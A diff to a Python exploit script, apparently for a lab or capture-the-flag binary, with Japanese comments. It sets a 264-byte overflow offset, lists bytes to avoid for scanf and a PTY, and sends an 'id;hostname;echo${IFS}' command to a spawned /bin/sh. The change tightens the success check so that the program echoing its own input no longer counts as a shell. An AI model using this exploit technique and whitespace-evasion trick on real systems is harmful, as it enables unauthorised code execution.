@@ -35,7 +35,11 @@ hello は「情報リークの口が無い」「引数設定ガジェットが�
 
 
 OFFSET = 264
-CMD = f"id;hostname;echo${{IFS}}{stage_marker(2)}"   # 突破口 A 用(空白は ${IFS} で回避)
+# 突破口 A 用。空白は ${IFS} で回避し、判定は展開後の "MARKER OK" で見る。
+# 以前は echo の引数をマーカー単体にしていたため、題材が入力を echo した出力
+# （printf("%s") は NUL までしか出さないので、戻り先アドレスに 0x00 が無いと
+# シェルコードまで丸ごと出る）でも判定が満たされ得た。
+CMD = f"id;hostname;echo${{IFS}}{stage_marker(2)}${{IFS}}OK"
 WHITESPACE = b"\t\n\x0b\x0c\r "                     # scanf(%s) を止めるバイト
 # canonical PTY 経由で送る 1 段目で避けるべきバイト(空白 + VEOF=0x04)
 PTY_BAD = WHITESPACE + b"\x04"
@@ -61,8 +65,10 @@ def pop_shell():
     body = out.split(b"\n", 1)[-1].decode(errors="replace").strip()
     # 成否を返す。以前は何も返さず、呼び出し側が None を「成功」と扱っていたため、
     # シェルが取れていなくても PASS し得た（レビューで発見）。
-    if stage_marker(2) not in out.decode(errors="replace"):
-        log.failure(f"期待した出力（{stage_marker(2)}）が出ていない")
+    # 判定は展開後の形（"MARKER OK"）で見る。題材は scanf で読んだ入力をそのまま
+    # printf("%s") で返すので、送った文字列がそのまま出ていても一致しない形にしてある。
+    if f"{stage_marker(2)} OK" not in out.decode(errors="replace"):
+        log.failure(f"期待した出力（{stage_marker(2)} OK）が出ていない")
         return False
     log.success("ASLR 有効のまま起動した /bin/sh の出力:\n%s", body)
     return True
